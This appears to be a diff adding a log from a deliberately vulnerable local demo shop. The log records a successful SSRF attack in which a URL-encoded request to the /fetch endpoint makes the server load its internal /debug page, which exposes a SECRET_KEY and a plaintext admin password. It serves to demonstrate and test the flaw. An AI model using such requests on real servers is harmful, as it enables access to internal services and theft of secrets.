@@ -1,0 +1,12 @@
+# SSRF - NAIVE (attack works)
+# The server fetched an internal-only URL for us: /debug leaks SECRET_KEY and plaintext passwords.
+
+---- REQUEST ----
+GET http://127.0.0.1:5001/fetch?url=http%3A%2F%2F127.0.0.1%3A5001%2Fdebug
+
+---- RESPONSE ----
+HTTP 200 OK
+Content-Type: text/html; charset=utf-8
+
+---- BODY (text) ----
+fetch Shop | Cart | Orders | Admin | Debug | signed in as guest INTENTIONALLY VULNERABLE DEMO - local use only. fetch Debug Shop | Cart | Orders | Admin | Debug | signed in as guest INTENTIONALLY VULNERABLE DEMO - local use only. Debug SECRET_KEY = naive-demo-secret admin@secureshop.local | Admin#12345 | adm
